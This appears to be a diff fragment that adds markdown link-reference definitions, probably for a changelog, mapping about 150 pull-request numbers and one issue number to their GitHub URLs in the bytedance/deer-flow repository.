+[#8486]: https://github.com/bytedance/deer-flow/pull/8486
+[#8487]: https://github.com/bytedance/deer-flow/pull/8487
+[#8489]: https://github.com/bytedance/deer-flow/pull/8489
+[#8493]: https://github.com/bytedance/deer-flow/pull/8493
+[#8494]: https://github.com/bytedance/deer-flow/pull/8494
+[#8505]: https://github.com/bytedance/deer-flow/pull/8505
+[#8506]: https://github.com/bytedance/deer-flow/pull/8506
+[#8507]: https://github.com/bytedance/deer-flow/pull/8507
+[#8509]: https://github.com/bytedance/deer-flow/pull/8509
+[#8511]: https://github.com/bytedance/deer-flow/pull/8511
+[#8512]: https://github.com/bytedance/deer-flow/pull/8512
+[#8513]: https://github.com/bytedance/deer-flow/pull/8513
+[#8514]: https://github.com/bytedance/deer-flow/pull/8514
+[#8515]: https://github.com/bytedance/deer-flow/pull/8515
+[#8518]: https://github.com/bytedance/deer-flow/pull/8518
+[#8520]: https://github.com/bytedance/deer-flow/pull/8520
+[#8521]: https://github.com/bytedance/deer-flow/pull/8521
+[#8522]: https://github.com/bytedance/deer-flow/pull/8522
+[#8523]: https://github.com/bytedance/deer-flow/pull/8523
+[#8524]: https://github.com/bytedance/deer-flow/pull/8524
+[#8525]: https://github.com/bytedance/deer-flow/pull/8525
+[#8529]: https://github.com/bytedance/deer-flow/pull/8529
+[#8531]: https://github.com/bytedance/deer-flow/pull/8531
+[#8537]: https://github.com/bytedance/deer-flow/pull/8537
+[#8539]: https://github.com/bytedance/deer-flow/pull/8539
+[#8540]: https://github.com/bytedance/deer-flow/pull/8540
+[#8542]: https://github.com/bytedance/deer-flow/pull/8542
+[#8544]: https://github.com/bytedance/deer-flow/pull/8544
+[#8545]: https://github.com/bytedance/deer-flow/pull/8545
+[#8553]: https://github.com/bytedance/deer-flow/pull/8553
+[#8556]: https://github.com/bytedance/deer-flow/pull/8556
+[#8557]: https://github.com/bytedance/deer-flow/pull/8557
+[#8558]: https://github.com/bytedance/deer-flow/pull/8558
+[#8561]: https://github.com/bytedance/deer-flow/pull/8561
+[#8564]: https://github.com/bytedance/deer-flow/pull/8564
+[#8566]: https://github.com/bytedance/deer-flow/pull/8566
+[#8568]: https://github.com/bytedance/deer-flow/pull/8568
+[#8574]: https://github.com/bytedance/deer-flow/pull/8574
+[#8575]: https://github.com/bytedance/deer-flow/pull/8575
+[#8576]: https://github.com/bytedance/deer-flow/pull/8576
+[#8580]: https://github.com/bytedance/deer-flow/pull/8580
+[#8588]: https://github.com/bytedance/deer-flow/pull/8588
+[#8589]: https://github.com/bytedance/deer-flow/pull/8589
+[#8590]: https://github.com/bytedance/deer-flow/pull/8590
+[#8591]: https://github.com/bytedance/deer-flow/pull/8591
+[#8593]: https://github.com/bytedance/deer-flow/pull/8593
+[#8595]: https://github.com/bytedance/deer-flow/pull/8595
+[#8597]: https://github.com/bytedance/deer-flow/pull/8597
+[#8598]: https://github.com/bytedance/deer-flow/pull/8598
+[#8600]: https://github.com/bytedance/deer-flow/pull/8600
+[#8607]: https://github.com/bytedance/deer-flow/pull/8607
+[#8608]: https://github.com/bytedance/deer-flow/pull/8608
+[#8614]: https://github.com/bytedance/deer-flow/pull/8614
+[#8617]: https://github.com/bytedance/deer-flow/pull/8617
+[#8621]: https://github.com/bytedance/deer-flow/pull/8621
+[#8623]: https://github.com/bytedance/deer-flow/pull/8623
+[#8626]: https://github.com/bytedance/deer-flow/pull/8626
+[#8627]: https://github.com/bytedance/deer-flow/pull/8627
+[#8629]: https://github.com/bytedance/deer-flow/pull/8629
+[#8630]: https://github.com/bytedance/deer-flow/pull/8630
+[#8631]: https://github.com/bytedance/deer-flow/pull/8631
+[#8633]: https://github.com/bytedance/deer-flow/pull/8633
+[#8634]: https://github.com/bytedance/deer-flow/pull/8634
+[#8638]: https://github.com/bytedance/deer-flow/pull/8638
+[#8639]: https://github.com/bytedance/deer-flow/pull/8639
+[#8644]: https://github.com/bytedance/deer-flow/pull/8644
+[#8647]: https://github.com/bytedance/deer-flow/pull/8647
+[#8648]: https://github.com/bytedance/deer-flow/pull/8648
+[#8649]: https://github.com/bytedance/deer-flow/pull/8649
+[#8651]: https://github.com/bytedance/deer-flow/pull/8651
+[#8656]: https://github.com/bytedance/deer-flow/pull/8656
+[#8659]: https://github.com/bytedance/deer-flow/pull/8659
+[#8660]: https://github.com/bytedance/deer-flow/pull/8660
+[#8662]: https://github.com/bytedance/deer-flow/pull/8662
+[#8668]: https://github.com/bytedance/deer-flow/pull/8668
+[#8670]: https://github.com/bytedance/deer-flow/pull/8670
+[#8675]: https://github.com/bytedance/deer-flow/pull/8675
+[#8678]: https://github.com/bytedance/deer-flow/pull/8678
+[#8680]: https://github.com/bytedance/deer-flow/pull/8680
+[#8682]: https://github.com/bytedance/deer-flow/pull/8682
+[#8685]: https://github.com/bytedance/deer-flow/pull/8685
+[#8688]: https://github.com/bytedance/deer-flow/pull/8688
+[#8690]: https://github.com/bytedance/deer-flow/pull/8690
+[#8692]: https://github.com/bytedance/deer-flow/pull/8692
+[#8695]: https://github.com/bytedance/deer-flow/pull/8695
+[#8697]: https://github.com/bytedance/deer-flow/pull/8697
+[#8698]: https://github.com/bytedance/deer-flow/pull/8698
+[#8700]: https://github.com/bytedance/deer-flow/pull/8700
+[#8701]: https://github.com/bytedance/deer-flow/pull/8701
+[#8703]: https://github.com/bytedance/deer-flow/pull/8703
+[#8704]: https://github.com/bytedance/deer-flow/pull/8704
+[#8708]: https://github.com/bytedance/deer-flow/pull/8708
+[#8713]: https://github.com/bytedance/deer-flow/pull/8713
+[#8714]: https://github.com/bytedance/deer-flow/pull/8714
+[#8719]: https://github.com/bytedance/deer-flow/pull/8719
+[#8720]: https://github.com/bytedance/deer-flow/pull/8720
+[#8721]: https://github.com/bytedance/deer-flow/pull/8721
+[#8728]: https://github.com/bytedance/deer-flow/pull/8728
+[#8731]: https://github.com/bytedance/deer-flow/pull/8731
+[#8735]: https://github.com/bytedance/deer-flow/pull/8735
+[#8736]: https://github.com/bytedance/deer-flow/pull/8736
+[#8739]: https://github.com/bytedance/deer-flow/pull/8739
+[#8742]: https://github.com/bytedance/deer-flow/pull/8742
+[#8746]: https://github.com/bytedance/deer-flow/pull/8746
+[#8748]: https://github.com/bytedance/deer-flow/pull/8748
+[#8751]: https://github.com/bytedance/deer-flow/pull/8751
+[#8752]: https://github.com/bytedance/deer-flow/pull/8752
+[#8757]: https://github.com/bytedance/deer-flow/pull/8757
+[#8758]: https://github.com/bytedance/deer-flow/pull/8758
+[#8760]: https://github.com/bytedance/deer-flow/pull/8760
+[#8761]: https://github.com/bytedance/deer-flow/pull/8761
+[#8762]: https://github.com/bytedance/deer-flow/pull/8762
+[#8763]: https://github.com/bytedance/deer-flow/pull/8763
+[#8765]: https://github.com/bytedance/deer-flow/pull/8765
+[#8766]: https://github.com/bytedance/deer-flow/pull/8766
+[#8770]: https://github.com/bytedance/deer-flow/pull/8770
+[#8771]: https://github.com/bytedance/deer-flow/pull/8771
+[#8772]: https://github.com/bytedance/deer-flow/pull/8772
+[#8777]: https://github.com/bytedance/deer-flow/pull/8777
+[#8779]: https://github.com/bytedance/deer-flow/pull/8779
+[#8781]: https://github.com/bytedance/deer-flow/pull/8781
+[#8784]: https://github.com/bytedance/deer-flow/pull/8784
+[#8785]: https://github.com/bytedance/deer-flow/pull/8785
+[#8787]: https://github.com/bytedance/deer-flow/pull/8787
+[#8788]: https://github.com/bytedance/deer-flow/pull/8788
+[#8790]: https://github.com/bytedance/deer-flow/pull/8790
+[#8792]: https://github.com/bytedance/deer-flow/pull/8792
+[#8793]: https://github.com/bytedance/deer-flow/pull/8793
+[#8796]: https://github.com/bytedance/deer-flow/pull/8796
+[#8798]: https://github.com/bytedance/deer-flow/pull/8798
+[#8799]: https://github.com/bytedance/deer-flow/pull/8799
+[#8801]: https://github.com/bytedance/deer-flow/pull/8801
+[#8802]: https://github.com/bytedance/deer-flow/pull/8802
+[#8807]: https://github.com/bytedance/deer-flow/pull/8807
+[#8813]: https://github.com/bytedance/deer-flow/pull/8813
+[#8817]: https://github.com/bytedance/deer-flow/pull/8817
+[#8822]: https://github.com/bytedance/deer-flow/pull/8822
+[#8829]: https://github.com/bytedance/deer-flow/pull/8829
+[#8849]: https://github.com/bytedance/deer-flow/pull/8849
+[#8854]: https://github.com/bytedance/deer-flow/pull/8854
+[#8862]: https://github.com/bytedance/deer-flow/pull/8862
+[#8863]: https://github.com/bytedance/deer-flow/pull/8863
+[#8864]: https://github.com/bytedance/deer-flow/pull/8864
+[#8867]: https://github.com/bytedance/deer-flow/pull/8867
+[#8870]: https://github.com/bytedance/deer-flow/pull/8870
+[#8884]: https://github.com/bytedance/deer-flow/pull/8884
+[#9099]: https://github.com/bytedance/deer-flow/issues/9099
